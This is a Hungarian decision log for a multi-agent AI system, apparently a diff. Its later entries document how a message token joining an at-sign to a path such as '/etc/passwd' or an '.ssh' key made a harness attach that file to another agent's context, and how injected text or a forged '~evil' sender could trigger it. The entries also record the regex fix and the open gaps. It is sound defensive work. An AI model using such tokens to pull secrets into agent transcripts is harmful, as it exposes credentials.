+`'daytime'`) a `runGeminiOrchestratorSweep`-en. `'daytime'` módban (1) a `route==='gemini'` kapu
+KIMARAD -- a nappali tick (store/gemini-day-draft-tick.sh) akkor is fusson, ha route=claude, mert
+az a NORMÁL napközbeni állapot, nem egy kiesés; (2) ha a hívó NEM adott át saját `callGemini`
+override-ot, a rangsoroló hívás a VALÓDI Gemini agy-útvonalra (`callGeminiViaAgy`) és a VALÓDI
+megosztott óránkénti/napi budgetre (`reserveGhostCallSlot`/`releaseGhostCallSlot`,
+`gemini-ghost-budget.ts`) vált a helyi modell helyett -- ugyanazt az 5/óra plafont costja, amit
+minden más valódi Gemini-hívás már megoszt. A quota-bridge útvonal (route=gemini kiesés-vezérlő,
+`gemini-ghost-runner.sh` folytonos ciklusa) ÉRINTETLEN marad: alapértelmezésben helyi modell (kártya
+0291283d), route-kapuzott -- Peti scope-mondata ("quota-bridge fallback path keeps its current
+behaviour unless you show it must change") szerint nem volt rá bizonyíték, hogy változnia kellene.
+
+**Kiterjedés (tudatosan szűk, mondd ki):** EZ A KÁRTYA KIZÁRÓLAG a rangsoroló lépést
+(`gemini-orchestrator.ts`, a Kesz-ha kritérium "exactly one Gemini call path is taken" tétele) kötötte
+a nappali módhoz. A drafting lépés (`gemini-orchestrator-draft.ts`) sosem hívott Gemini-t (szándékosan
+mindig helyi, decision B, kártya 21fbc293) -- ezen a módváltás nem érint semmit. A review lépés
+(`gemini-orchestrator-draft-review.ts`) ÉRINTETLEN maradt: még route=gemini-hez kötött, helyi modell
+alapértelmezéssel -- ha a nappali módban Gemini-alapú draft-review is kell, az külön kártya, mert a
+Kesz-ha kritérium és a hibareprodukció csak a rangsorolást nevezte meg.
+
+A kapcsolás menete: `gemini-ghost-runner.sh` `--once` hívásakor (EGYETLEN hívója
+`gemini-day-draft-tick.sh`; a `quota-bridge.py` sosem ad `--once`-t) exportálja
+`GEMINI_GHOST_INVOCATION_MODE=daytime`-ot a node-gyerekeknek; a folytonos ciklus alapértéke
+`quota-bridge` marad. `gemini-orchestrator.ts`'s `runAsEntryPoint()` ebből olvassa ki a módot
+(`resolveInvocationModeFromEnv`, fail-safe: bármi más mint a szó szerinti `"daytime"` ->
+`'quota-bridge'`).
+
+**Külön mért hiba, ugyanazon kártyán fixelve: a 60%-os GPU-util kapu nem volt valódi a nappali
+tick-re.** MikroB mérése (komment 43880, `store/gemini-day-draft-tick.log`): a 2026-12-08 21:55:12
+tick "ADMIT ok ... util=99%"-ot logolt, holott a kapu állítólag 60% felett tart. Gyökérok (kódból
+LEVEZETVE, nem találgatva): `vram-guard-check.sh` saját belépési hiszterézise
+(`util_hold_entry_seconds`, alap 5s) csak akkor erősíti meg a HOLD-ot, ha UGYANAZ a magas érték egy
+MÁSODIK híváson is megjelenik, legalább ennyi másodperccel később -- a gyakran hívó (pl.
+`offload-dispatch.sh`, `local-llm.sh`) ezt a második hívást "ingyen" megkapja a saját ütemezéséből,
+a legfeljebb óránkénti 5 tick-es nappali hívó NEM: egy, az órák közti szünetnél rövidebb GPU-csúcs
+pontosan egyszer látszik, ami a hiszterézist sosem erősíti meg. Fix: `gemini-day-draft-tick.sh`
+az első ADMIT után egy megerősítő újraolvasást végez (`CONFIRM_DELAY_S`, alap 6s, a guard saját
+`util_hold_entry_seconds` alapértéke felett), és csak akkor dispatchel, ha a megerősítés is ADMIT.
+
+**Ellenőrzés:** `src/__tests__/gemini-orchestrator.test.ts` 4 új teszt (daytime+route=claude fut,
+budget-slot foglalás, 6. hívás a budget-en elutasítva, override nélküli alapértelmezés a valódi
+agy-útvonalat választja) -- mind piros a fix előtt (TS2554, az 5. paraméter még nem létezett),
+zöld utána. `store/gemini-day-draft-tick.selftest.sh` 11/11 zöld (+5 új eset); mutáció-
+visszaállítás (a fix kivétele -> pontosan a 3 új eset piros; visszaállítás -> mind zöld,
+byte-azonos fájl). `store/gemini-ghost-runner.selftest.sh` 14/14 zöld (+2 új eset); ugyanaz a
+mutáció-kör (kivétel -> pontosan a 2 új eset piros; visszaállítás -> mind zöld, byte-azonos).
+`fleet-test.sh` a négy érintett gemini teszt-fájlon: 246/246 zöld.
+
+**Nincs benne:** `gemini-orchestrator-draft.ts` és `gemini-orchestrator-draft-review.ts` kódja nem
+módosult; a quota-bridge/route=gemini útvonal viselkedése nem változott.
+
+**Ki döntött:** backend2 (gyökérok-vizsgálat kódból, fix, mérés); Peti (15453, a nappali mód
+irányának eldöntése); MikroB (43880, a GPU-util kapu hibájának mérése).
+
+**Hivatkozás:** kártya 5a12a502; MikroB komment 43880 a kártyán; `src/gemini-orchestrator.ts`;
+`store/gemini-ghost-runner.sh`; `store/gemini-day-draft-tick.sh`; `store/vram-guard-check.sh`;
+`src/gemini-ghost-budget.ts`; `src/gemini-ghost-local.ts`; kártya 0291283d (helyi-modell alap,
+érintetlen); kártya 21fbc293 (draft lépés, mindig helyi).
+
+## 2026-12-09 -- Kártya 9aeac76f: Dashboard "LLM today" csempe local/freellm/online szétválasztása
+
+**Döntés:** a `web/app-llm-chain.js`-ben lévő `llmChainTotals(stages)` a 'local' és 'freellm' szakaszt
+egyetlen "local" vödörbe összegzi (ez a slider-összefoglalóhoz jó, ott a döntés tényleg csak
+helyi-vs-fizetett), de a Dashboard Overview "LLM today" csempéje (`web/app-overview.js`,
+`loadLlmTodayTile`) ugyanezt a függvényt hívta, és a `overview.llmToday.chain_calls` i18n-kulcs
+"{local} helyi / {online} online" szöveggel jelenítette meg -- a FreeLLM-hívásokat "helyi"-ként
+mutatta, elrejtve, hogy nem a GPU szolgálta ki őket. Új, tisztán funkcionális segédfüggvény
+(`llmChainBySource(stages)`) a meglévő `llmChainTotals` MELLETT (nem helyette, mert a slider-
+összefoglaló és a költség-csempe kontraktusa a 2-vödrös alakra van pinelve a
+`llm-chain-module.test.ts`-ben): minden szakaszt (`local`, `freellm`, `online`) név szerint olvas ki,
+hiányzó szakaszra `{calls:0, ok:0, error:0}`-t ad (soha nem hibát), és `error = max(0, calls - ok)`.
+A csempe most ezt hívja, három külön számmal (`local`, `freellm`, `online`), mindegyikhez `ok`/`err`
+számmal, az i18n szöveg (en/hu `fork-*.js`) ennek megfelelően bővült.
+
+**Miért nem a meglévő `llmChainTotals` módosítása:** azt a slider-összefoglaló (`loadLlmOffloadChainSummary`)
+és a költség-csempe (`loadLlmLedgerCostEstimate`, indirekt, csak `data.cost`-ot néz) is hívja, és a
+`llm-chain-module.test.ts` a 2-vödrös `{local, online}` visszatérési alakot kontraktusként rögzíti --
+ennek megváltoztatása más, nem e kártya által kért felületet tört volna el kérdés nélkül (kódminőségi 5.
+elv).
+
+**Ellenőrzés:** `llm-chain-module.test.ts` (új `llmChainBySource` leírás-blokk, 5 teszt: szétválasztás,
+hiányzó szakasz, nem-tömb/NaN bemenet, negatív hibaszám tiltása), `overview-llm-today-tile.test.ts`
+(új teszt: a csempe a `llmChainBySource`-t hívja, NEM a `llmChainTotals`-t), `llm-chain.test.ts`
+(backend route, érintetlen, 13/13 zöld) -- mind 40/40 zöld; `lang-overlay-pilot-zero-drift.test.ts`
+fixture-jei (`lang-overlay-pilot-snapshot-{en,hu}.json`) frissítve az új `chain_calls` szöveggel,
+különben a pre-split snapshot-pin hamis diffet jelzett volna; `tsc --noEmit` tiszta.
+
+**Nincs benne:** a backend `/api/llm/chain` válasz-alakja nem módosult (a `stages[].ok`/`calls` mező
+már eddig is létezett, `src/web/routes/llm-chain.ts`); a slider-összefoglaló és a költség-csempe
+szövege/viselkedése nem változott.
+
+**Ki döntött:** MikroB (kártya-szöveg, Peti 15444 nyomán); fron-ted (gyökérok + fix + teszt).
+
+**Hivatkozás:** kártya 9aeac76f; kapcsolódó kártyák 954a6a93 (BE `/api/llm/chain`), 133a9ec2 (FE
+kliens), f1e33cfb (Overview csempe); `web/app-llm-chain.js`, `web/app-overview.js`,
+`web/lang/fork-en.js`, `web/lang/fork-hu.js`, `src/__tests__/llm-chain-module.test.ts`,
+`src/__tests__/overview-llm-today-tile.test.ts`,
+`src/__tests__/fixtures/lang-overlay-pilot-snapshot-{en,hu}.json`.
+
+## 2026-12-09 -- Kártya 5a12a502 utólagos javítás: az első éles nappali tick blokkolt volt -- a `--kartya` a budget-sentinelt kapta, nem valódi kártya-id-t
+
+**Döntés:** MikroB élő ellenőrzése (Kesz-ha #3, komment 43955) az első valódi nappali ticket
+(2026-12-09 07:19:19) `reason=blocked`-dal, a `gemini-agy-call.sh` 9 ms alatti, hálózati hívás
+előtti exit 3-ával találta. Gyökérok (sp-systematic-debugging): a fenti kártya `daytime` módú
+drótozása a `--kartya` paraméternek a `ORDERING_BUDGET_CARD_ID` ('n/a (ordering-sweep)') budget-
+könyvelési kulcsot adta át, nem egy valódi kártya-id-t -- a `gemini-agy-call.sh` viszont 8
+hexa-karakteres kártya-id-t követel (N3, kártya 09117e0a) és mindenre máshogy elutasít, mielőtt
+bármit elküldene. A hiba a saját commit-om regressziója: a local-LLM-re-váltás ELŐTTI kód (commit
+`2efbf1f2c`) a rangsorolásra jogosult kártyák közül az ELSŐ valódi id-jét használta ugyanerre a
+célra -- a nappali mód drótozása ezt figyelmen kívül hagyta.
+
+**Javítás:** `src/gemini-orchestrator.ts` `runGeminiOrchestratorSweep`-je a `daytime` ágban most a
+ténylegesen jogosult (`isEligibleForGeminiOrdering`) kártyák közül az elsőnek a saját id-jét adja
+át `--kartya`-ként, a `2efbf1f2c` mintáját visszaállítva. A `gemini-agy-call.sh` maga NEM változott
+(a hexa-validáció helyes, biztonsági okból szigorú -- kártya 09117e0a).
+
+**Ellenőrzés:** új regressziós teszt a `--kartya` argv-érték tényleges tartalmára (nem csak arra,
+hogy a script meghívódott) -- piros a fix előtt (`expected 'n/a (ordering-sweep)' to be 'only1'`),
+zöld utána. `npx vitest run src/__tests__/gemini-orchestrator.test.ts` -> 99/99 zöld. `npx tsc
+--noEmit -p .` és `npx eslint src/gemini-orchestrator.ts src/__tests__/gemini-orchestrator.test.ts`
+tiszta.
+
+**Ki döntött:** backend2 (gyökérok-vizsgálat, fix, teszt); MikroB (43955, az élő ellenőrzés és a
+visszanyitás).
+
+**Hivatkozás:** kártya 5a12a502; MikroB komment 43955 a kártyán; commit `2efbf1f2c` (az eredeti,
+helyes minta); `src/gemini-orchestrator.ts`; `src/__tests__/gemini-orchestrator.test.ts`;
+`store/gemini-agy-call.sh` (nem módosult, csak hivatkozott).
+
+## 2026-12-09 -- Kártya d3191c84: CleanCore-nevek kivezetése, Step 2 utolsó két fájlneve
+
+**Döntés:** a `CLEANCORE_*`-\>`MIKROB_*`/`MOPSION_*` átállás Step 2 (fájlnevek) 10 pár közül 8 már
+szimlinkkel migrálva volt (`cleancore-*.sh` -> `mopsion-*.sh`), `cleancore-gate-worktree.sh` pedig
+már teljesen ki volt vezetve (nincs ilyen fájl, csak `mopsion-gate-worktree.sh`). A maradék két,
+még valódi fájlként létező pár (`cleancore-landed-check.py`, `cleancore-merge-resolve.py`) `git mv`-vel
+átnevezve `mopsion-landed-check.py` / `mopsion-merge-resolve.py`-ra, a régi nevek szimlinkké váltak
+(ugyanaz a minta, mint a másik 8-nál). A `src/web/kanban-landed-guard.ts` két élő hivatkozása
+(kommentsor + a felhasználónak szóló blokk-üzenet szövege) frissítve az új névre.
+
+**Hatókör-pontosítás:** a `mopsi-*.sh` / `agent-worktree-mopsi.sh` / `mopsi-gate-worktree.sh`
+scriptek NEM ennek az átállásnak a részei -- egy másik, különálló repóhoz (R4CK/Mopsi, kártya
+7feb477b/430466de) tartoznak, a `mopsi-land.sh` fejrésze szerint. Nem lettek hozzáérve.
+
+**Nincs benne (Step 3, külön kör):** a régi `cleancore-*` nevek explicit kiírása 11 `store/*.sh`/
+`*.selftest.sh` hívóhelyen (pl. `marveen-land.sh`, `landing-downward-check.sh`) nem változott --
+ezek a szimlinken át továbbra is működnek, a tényleges kivezetés a kártya saját 3. lépése szerint
+csak akkor jöhet, ha minden futó session az átállás után indult.
+
+**Ellenőrzés:** `grep -rln "cleancore-landed-check\|cleancore-merge-resolve" src/` üres a módosítás
+után (nincs élő forrás-hivatkozás a régi névre); a két új fájl ugyanazt a tartalmat viszi, mint a
+régi (git mv, nem copy+paste); a két régi nevű fájl most szimlink a `ls -la` szerint.
+
+**Ki döntött:** fullstack (self-advance, rule 11).
+
+**Hivatkozás:** kártya d3191c84; szülő/kapcsolódó kártyák 22835648 (Rename 1/3, done), 7feb477b/
+430466de (R4CK/Mopsi, nem ez a kártya érinti); `store/mopsion-landed-check.py`,
+`store/mopsion-merge-resolve.py`, `src/web/kanban-landed-guard.ts`.
+
+## 2026-12-09 -- Kártya 5a12a502 fix3: a "reason=network" diagnosztikai vakfolt -- a valódi agy-hívás sosem indult el
+
+**Döntés:** MikroB élő ellenőrzése (2026-12-09 08:32:40 és 08:39:33) szerint az előző javítás után
+az első valódi nappali tickek a wrapper hexa-kapuján már átmentek (nincs több `reason=blocked`),
+de `reason=network`-kel buktak, 0.137-0.223 s alatt. Vizsgálat (read-only, tick nem kényszerítve):
+`store/seged-hivo` alatt a mai napra NINCS per-hívás nyers log fájl (`ls -lat` -- csak egy,
+november 5-i fájl van ott), és a `seged-hivo-naplo.jsonl`-ben (178 sor) EGYETLEN sor sincs
+`hivo=mikrob`-bal. Ez azt jelenti: a valódi `scripts/seged-hivo.py` motor-hívás (a
+`gemini-agy-call.sh` 241. sora) soha nem indult el ezekre a ticekre -- a hiba a
+`gemini-agy-call.sh` SAJÁT, motor-hívás ELŐTTI kapuinak egyikében van (dashboard-elérhetőség
+curl, kategória-ellenőrzés python, vagy az óránkénti-keret heredoc), NEM egy valódi
+hálózati/DNS/egress problémában, a `reason=network` elnevezés ellenére -- az a
+`gemini-orchestrator.ts` saját, minden fel-nem-ismert kilépési kódot "network"-nek címkéző
+catch-all ága, aminek a `detail` mezője sosem öröklődik tovább sehova. Az óránkénti-keret heredoc
+logikáját önállóan, biztonságosan (kvótát nem fogyasztva) lefuttatva nem dobott hibát -- ez
+SZŰKÍTI, de nem zárja ki teljesen a gyanút. A dashboard maga most egészséges (200, 10 ms), de ez
+nem bizonyítja, mi volt a hívás pillanatában.
+
+**Javítás (diagnosztikai, NEM gyökér-ok javítás):** `src/gemini-orchestrator.ts`
+`callGeminiViaAgy()`-ja mostantól `console.error`-ral kiírja a tényleges exit-kódot, szignált és
+a (kulcs-redaktált, levágott) stderr/stdout-farkot, KIZÁRÓLAG a fel-nem-ismert (0/3/4/5-től
+eltérő) kilépési kódok ágán -- a már értett kódoknál (0 ok, 3 blokkolt, 4 timeout, 5 kvóta) nem
+logol semmit. A `gemini-ghost-runner.sh` `run_tick()`-je ezt már a `gemini-ghost-runner.log`-ba
+irányítja, tehát a KÖVETKEZŐ természetes tick (nincs kényszerítve) megadja a pontos hibát,
+találgatás helyett.
+
+**Ellenőrzés:** új tesztek a `gemini-orchestrator.test.ts`-ben: a log tartalmazza a status/stderr/
+stdout-ot fel-nem-ismert kódnál; egy kulcs-alakú token redaktálva van; a 0/3/4/5 kódoknál NINCS
+logolás. `npx vitest run src/__tests__/gemini-orchestrator.test.ts` -> 102/102 zöld. `npx tsc
+--noEmit -p .` és `npx eslint src/gemini-orchestrator.ts src/__tests__/gemini-orchestrator.test.ts`
+tiszta.
+
+**Ki döntött:** MikroB (élő ellenőrzés, a diagnosztikai feladat kiadása); backend2 (vizsgálat,
+instrumentáció).
+
+**Hivatkozás:** kártya 5a12a502; MikroB üzenet 30244; `src/gemini-orchestrator.ts`;
+`src/__tests__/gemini-orchestrator.test.ts`; `store/gemini-agy-call.sh`, `scripts/seged-hivo.py`,
+`store/gemini-ghost-runner.sh` (nem módosultak, csak vizsgálva).
+
+## 2026-12-09 -- Kártya d4785c3d: szerepenkénti "Kiváló munka így néz ki" blokk a seed ügynök-promptokban
+
+**Döntés:** mind a 16 `seed-fleet-agents/<ügynök>/CLAUDE.md` kap egy 6 soros blokkot (címsor, 4
+ellenőrizhető, szerepre szabott ismérv, üres sor) a szerepleírás után. A változás csak hozzáad:
+96 sor be, 0 sor ki, generált blokkon belülre semmi nem került. A klóncsaládok (backend x3, qa x2,
+cybersec x2, fron-ted + fron-teddy) azonos szöveget kapnak.
+
+**Miért:** a promptok tiltásokat sorolnak (6-18 találat fájlonként), de azt nem mondják meg, mi a
+jó munka; MikroB mérése szerint 18 fájlból 1-ben volt ilyen szakasz (Peti Telegram 15464).
+
+**Határok:** a blokk minőségi léc, nem új szabály (a címsor kimondja); a verdikt-tokenek alakját
+és helyét csak megismétli, nem változtatja. `Fix-Direction:` és `Pair-BE:` token szándékosan nem
+szerepel benne. Az élő `agents/<név>/CLAUDE.md` fájlok nincsenek a repóban, azokat ez a commit nem
+érinti: külön, mentéssel és MikroB jóváhagyásával kerül beléjük. Az `elemzo` és a `prompty` szerepnek
+nincs seed fájlja; a prompty saját promptját nem a prompty szerkeszti.
+
+**Visszaállítás:** a commit revertje.
+
+**Ki döntött:** MikroB (msg 30361), kivitelezés: prompty.
+
+## 2026-12-09 -- Kártya eac1aef6: inter-agent kézbesítés -- '@' + abszolút/home útvonal token semlegesítése
+
+**Döntés:** cybered mérése (üzenet 30210, MEGFIGYELES a saját session-transzkriptjéből) szerint a
+Claude Code harness egy bejövő, user-turn szövegként kézbesített inter-agent üzenetben szó szerint
+szereplő, az at-sign-t egy abszolút útvonal elejével (`/etc/passwd`) összeillesztő tokent (egy
+redakciós repró idézeteként egy dispatchben) @-fájl-említésként kezel, és a fájl tartalmát a FOGADÓ
+ügynök kontextusához és transzkriptjéhez csatolja. Két előfordulás mérve: 2026-12-08T21:02:52Z és
+2026-12-09T04:53:35Z (UTC); a backend ügynök függetlenül, egy megmagyarázatlan "Read /etc/passwd"
+tool-eredményként jelentette ugyanezt a c1dee01d kártya 7. körében. Kockázat: bármely üzenet, ami
+egy at-sign-t egy olvasható útvonallal összeillesztve idéz (pl. egy kulcsfájl a home-mappa `.ssh`
+alatt, vagy egy token-fájl a `store/`-ban), bemásolja azt a fájlt egy másik ügynök kontextusába és
+jsonl-transzkriptjébe -- egy társ vagy egy injektált szöveg ezt ki tudja váltani. (Ez a sor is
+szándékosan szóközzel bontja a tokent -- lásd a javítás elve lent.)
+
+**Javítás:** `src/prompt-safety.ts`-ben új `neutralizeAtPathMentions()` -- egy látható szóközt szúr
+az at-sign és az utána közvetlenül álló `/` vagy `~` közé (at-sign+`/etc/passwd` -> at-sign+szóköz+
+`/etc/passwd`), a sima at-sign+ügynöknév említést és a föderációs at-sign+`rendszer/ügynök`
+cím-formát érintetlenül hagyva (azok az at-sign után nem `/` -- illetve nem `~` -- karakterrel
+kezdődnek). Alkalmazva mind az ÖT wrap-függvényben (`wrapUntrusted`, `wrapUntrustedFetch`,
+`wrapTrustedPeer`, `wrapScheduledTask`, `wrapChannelInbound`), amelyek a tárolt-sortól független
+SINGLE SOURCE-ot jelentik minden saját kézbesítési útra (tmux-inject router, a főügynök
+drain-inbox pull endpointja, a fleet-nudger relays -- ezek is a `/api/messages`-en keresztül, nem
+saját wrap-pel --, és az ütemezett-feladat szöveg). Egy MÁSODIK, önálló előfordulást is talált a
+vizsgálat: a `src/web/agent-message-wrap.ts` `wrapAgentMessageForDelivery` a feladó-sor
+PREFIXÉBE (a wrap-en KÍVÜLRE) a nyers `fromAgent` mezőt teszi be, közvetlenül egy sablon-literál
+at-sign karakter UTÁN -- és a `POST /api/messages` a `from` mezőre a nem-üres követelményen túl
+semmilyen karakterkészlet-megkötést nem tesz (`classifyAgentMessage` csak a `/`-t különbözteti meg,
+azt a föderációs ágra irányítva, ami itt `safeFrom`-ot használ, nem a nyers stringet). Egy
+`~evil` feladó-id (nincs benne `/`, tehát nem föderációs) emiatt a sorban az at-sign után
+közvetlenül a `~evil`-t renderelte volna -- pontosan a home-útvonal-említés alakot, a trusted-peer
+keretező szövegben. Javítva: a megjelenítendő feladó-nevet az at-sign+fromAgent PÁR egységes
+semlegesítésével építi fel (`neutralizeAtPathMentions` az összeillesztett sztringre, majd az első
+karakter levágásával), ami a feladó-id ELEJÉN és KÖZEPÉN lévő mintát is elkapja, nem csak az
+elejét. A stored `agent_messages` sor NEM módosul -- csak a kézbesítéskor épülő prefix/wrap
+szöveg.
+
+**Ellenőrzés:** új `src/__tests__/at-path-mention-neutralize.test.ts` -- RED a fix előtt (11/15
+teszt elbukott: `neutralizeAtPathMentions is not a function`, illetve a wrap-ek nem semlegesítettek),
+GREEN utána (15/15). Regressziómentesség: a kapcsolódó meglévő szviteken (`prompt-safety.test.ts`,
+`channel-inbound-framing.test.ts`, `urgent-wrap-label.test.ts`, `area-agent-sender-label.test.ts`,
+`origin-note-sanitize.test.ts`, `federation-classify.test.ts`, `message-injection-flag.test.ts`,
+`message-freshness-suffix.test.ts`, `message-freshness-wiring.test.ts`, `router-batch-inject.test.ts`,
+`message-batch-inject.test.ts`, `router-urgent-delivery.test.ts`) `npx vitest run` -> 172/172 zöld.
+`npx tsc --noEmit -p .` és `npx eslint src/prompt-safety.ts src/web/agent-message-wrap.ts
+src/__tests__/at-path-mention-neutralize.test.ts` tiszta. A tényleges élő-kézbesítési próbát (egy,
+az at-sign-t egy olvasható útvonallal összeillesztő tokent tartalmazó üzenet egy teszt-ügynöknek,
+annak transzkriptjében nincs csatolt fájl) a kártya "Kész, ha" sora szerint MikroB végzi el.
+
+**Ki döntött:** cybered (gyökér-mérés, üzenet 30210); MikroB (dispatch, kártya eac1aef6); backend2
+(a két delivery-pont azonosítása, fix, teszt).
+
+**Hivatkozás:** kártya eac1aef6; cybered üzenet 30210; kártya c1dee01d (a backend ügynök
+független megfigyelése); `src/prompt-safety.ts`; `src/web/agent-message-wrap.ts`;
+`src/__tests__/at-path-mention-neutralize.test.ts`.
+
+## 2026-12-09 -- Kártya eac1aef6 (delta kör): CYBERSEC NO-GO lezárása -- replay-út bekötve, relatív útvonal-formák szűkítve
+
+**Döntés:** cybersec2 NO-GO-t adott (komment 44043, Gate-SHA 608c7fc50) az első körre, mert a
+`scripts/watchdog-replay.py` (session-restart utáni újraküldés) a tárolt sor NYERS tartalmát írta
+be tmux-ba, a semlegesítő függvényt teljesen megkerülve (F-1, blokkoló). MikroB döntése (komment
+44044) ezt hatáskörnek minősítette, és a relatív útvonal-formák (F-2) közül a pont-perjel és a
+kettőspont-pont-perjel alakot ("./x", "../x") szintúgy hatáskörbe vette -- a bare relatív alak
+(szó/szó, pont nélkül) viszont KIMARAD, mert az npm-scope csomagnevekkel és a föderációs
+rendszer/ügynök cím-formával ütközne; ennek méréses eldöntése külön kártyára megy.
+
+**Javítás:** a `src/prompt-safety.ts`-beli `neutralizeAtPathMentions()` regexe kiegészült a
+pont-perjel/kettőspont-pont-perjel alakkal (`/@(\.{1,2}\/|[/~])/g`), a bare relatív és a
+föderációs cím-forma érintetlen marad. A replay-útra (`scripts/watchdog-replay.py`) a JAVÍTÁS NEM
+egy második, önálló regex: egy új vékony CLI-wrapper (`scripts/neutralize-at-path-mentions.ts`,
+futtatva `npx --no-install tsx`-szel) stdin-ről olvassa a tartalmat, a VALÓS
+`neutralizeAtPathMentions()`-t hívja, és stdout-ra írja a semlegesített szöveget -- a python script
+ezt subprocess-ként hívja minden replay-elt üzenet tartalmára, mielőtt a tmux-ba beírná. Fail-closed:
+ha a semlegesítő-hívás bármiért elhasal (hiányzó node_modules, timeout, nem-nulla kilépőkód), az
+adott üzenetet NEM küldi ki nyersen -- kihagyja (a következő watchdog-körre marad), és erről stderr-
+re ír. A `scripts/watchdog.sh` mostantól átadja a telepítési gyökér útját (`$INSTALL_DIR`) hatodik
+argumentumként a replay-scriptnek, hogy az tudja, honnan futtassa a CLI-wrappert; a paraméter
+visszafelé kompatibilis (ha hiányzik, a script saját fájl-helyéből számolja ki, ahogy korábban).
+
+cybersec2 LOW-besorolású F-3/F-4 leletei (TS alias a kódrészletekben, teszt-hiányok): az alias-
+átírást MikroB elfogadhatónak ítélte (csak olvashatósági kérdés, dokumentálva itt, kód NEM
+módosult); a teszt-hiányokat (replay-út, e-mail, npm-scope, decorator, Gate-SHA-sor) pótoltam, mivel
+olcsón ment.
+
+**Ellenőrzés:** `src/__tests__/at-path-mention-neutralize.test.ts` -> 23/23 zöld (8 új teszt: 2 a
+pont-perjel/kettőspont-pont-perjel alakra, 2 negatív kontroll a bare-relatív/dot-fájl alakra, 3 az
+F-4 hiány-listára -- e-mail, decorator, Gate-SHA-sor -- plusz az npm-scope már meglévő negatív
+kontroll kiegészítve). `src/__tests__/send-honesty-round2.test.ts` -> 16/16 zöld, benne egy új teszt
+(F-1: egy replay-elt, at-sign+abszolút-útvonal tartalmú üzenet a tmux-naplóban már semlegesítve
+érkezik). Mutáció-teszt (saját, TDD-fegyelem): a `safe_content = neutralize(content)` sort
+ideiglenesen `safe_content = content`-re cserélve az F-1 teszt PIROSRA váltott (a nyers at-sign+
+`/etc/passwd` megjelent a tmux-naplóban) -- visszaállítva, újra ZÖLD. Teljes kapcsolódó szvit (15
+fájl, 207 teszt) -> 207/207 zöld. `npx tsc --noEmit -p .` tiszta. `npx eslint` a módosított
+TS-fájlokon tiszta (a `scripts/*.ts` fájlokat az eslint-konfiguráció eleve kihagyja -- ez
+előzetesen is így volt, pl. `scripts/secret-gate.ts`-nél ellenőrizve, nem ebben a körben
+keletkezett rés). `bash -n scripts/watchdog.sh` és a python `ast.parse` a replay-scripten tiszta.
+
+Nyitott, nem ebben a körben zárt rések (nem elhallgatva): a cybersec2 által észlelt IDÉZETT
+abszolút-útvonal alak (at-sign+idézőjel+`/etc/passwd`) MikroB döntésében nem szerepelt explicit
+hatáskörként, ezért NEM lett lezárva; a bare relatív alak élő binárison mért döntése külön
+követő-kártyára megy; a `CLAUDE_CODE_DISABLE_FILE_MENTIONS` env-opció ugyanúgy nem lett bevezetve
+(Peti jóváhagyása kéne, a döntés szerint).
+
+**Ki döntött:** cybersec2 (NO-GO + F-1/F-2/F-3/F-4 leletek, komment 44043); MikroB (ítélet +
+hatáskör-bontás, komment 44044); backend2 (replay-út bekötése, regex-bővítés, tesztek).
+
+**Hivatkozás:** kártya eac1aef6; kommentek 44043 (cybersec2 NO-GO), 44044 (MikroB-döntés);
+`src/prompt-safety.ts`; `scripts/watchdog-replay.py`; `scripts/watchdog.sh`;
+`scripts/neutralize-at-path-mentions.ts`; `src/__tests__/at-path-mention-neutralize.test.ts`;
+`src/__tests__/send-honesty-round2.test.ts`.
+
+## 2026-12-09 -- Kártya eac1aef6 (2. delta kör): az idézett útvonal-forma is hatáskörbe került
+
+**Döntés:** MikroB (komment 44055) az előző kör REVIEW-jára (44054, c5c4e78b) reagálva az idézett
+alakot ("at-sign + idézőjel + abszolút/home/pont-perjel/kettőspont-pont-perjel útvonal", dupla ÉS
+egyes idézőjellel) hatáskörbe vette -- ugyanaz a támadás, mint az idézetlen forma, mert a harness
+elfogad idézett említést a szóközt tartalmazó útvonalakhoz, tehát nyitva hagyva a megkerülés
+életben marad. A bare relatív forma továbbra is a követő-kártyán marad.
+
+**Javítás:** `src/prompt-safety.ts` -- `AT_PATH_MENTION_RX` egy opcionális idézőjel-csoporttal
+bővült az at-sign és az útvonal-kezdő karakter (perjel/tilde/pont-perjel/kettőspont-pont-perjel)
+közé (`/@(["']?)(\.{1,2}\/|[/~])/g`), a csere pedig a szóközt az idézőjel ELÉ szúrja be
+(`'@ $1$2'`), nem mögé -- így az idézőjel látható marad, csak az at-sign és a teljes (idézőjel+
+útvonal) blokk közé kerül szóköz. Idézett bare relatív ("@'types/node'") és idézett sima említés
+("@\"backend2\"") érintetlen marad, mert az idézőjel UTÁN nem útvonal-kezdő karakter áll.
+
+**Ellenőrzés:** `src/__tests__/at-path-mention-neutralize.test.ts` -> 31/31 zöld (8 új teszt: 6
+pozitív -- dq/sq abszolút, dq/sq home, dq pont-perjel, sq kettőspont-pont-perjel -- és 2 negatív
+kontroll -- idézett bare-relatív, idézett sima említés). RED-BEFORE megerősítve: mind a 6 pozitív
+teszt a fix előtt elbukott, a 2 negatív kontroll már akkor is zöld volt (helyesen, mert azokon a
+régi regex sem változtatott volna). Mutáció-teszt (saját): a regexet ideiglenesen visszaállítva az
+idézőjel-csoport NÉLKÜLI alakra, a 6 pozitív teszt PIROSRA váltott, a 2 negatív kontroll ZÖLD
+maradt -- pontosan a két csoport, aminek változnia/nem változnia kellett. Visszaállítva, `git diff`
+tiszta (nincs mutáns-maradvány), újra 31/31 zöld. Teljes kapcsolódó szvit (15 fájl) -> 215/215
+zöld. `npx tsc --noEmit -p .` és `npx eslint src/prompt-safety.ts
+src/__tests__/at-path-mention-neutralize.test.ts` tiszta.
+
+A `scripts/neutralize-at-path-mentions.ts` CLI-wrapper és a `scripts/watchdog-replay.py` replay-út
+VÁLTOZATLAN -- mindkettő a `neutralizeAtPathMentions()`-t hívja, tehát a bővített regex rajtuk
+keresztül is automatikusan érvényes, nincs második hely, amit módosítani kellene.
+
+**Ki döntött:** MikroB (ítélet, komment 44055); backend2 (regex-bővítés, tesztek, mutáció-ellenőrzés).
+
+**Hivatkozás:** kártya eac1aef6; komment 44055 (MikroB-döntés); `src/prompt-safety.ts`;
+`src/__tests__/at-path-mention-neutralize.test.ts`.
+
+## 2026-12-08 -- Beacon-redakciós korpusz: 3 redaktor bare-shape hiánya pótolva (kártya c1dee01d, Beacon Phase 1/1)
+
+**Mi történt:** Peti jóváhagyta a Beacon (Asymptote-Labs/agent-beacon, MIT) Phase 1-ét: a
+`pkg/asymptoteobserve/privacy.go`-ban (@ 5fedb2dc716b64d0e0d48feb9a6e50f8a13e5875, read-only
+referencia, sosem futtatva/importálva) felsorolt token-prefix listát és negatív-kontroll mintát
+összevetettük a saját három redaktorunkkal: `scripts/hooks/activity_memory_capture.py`,
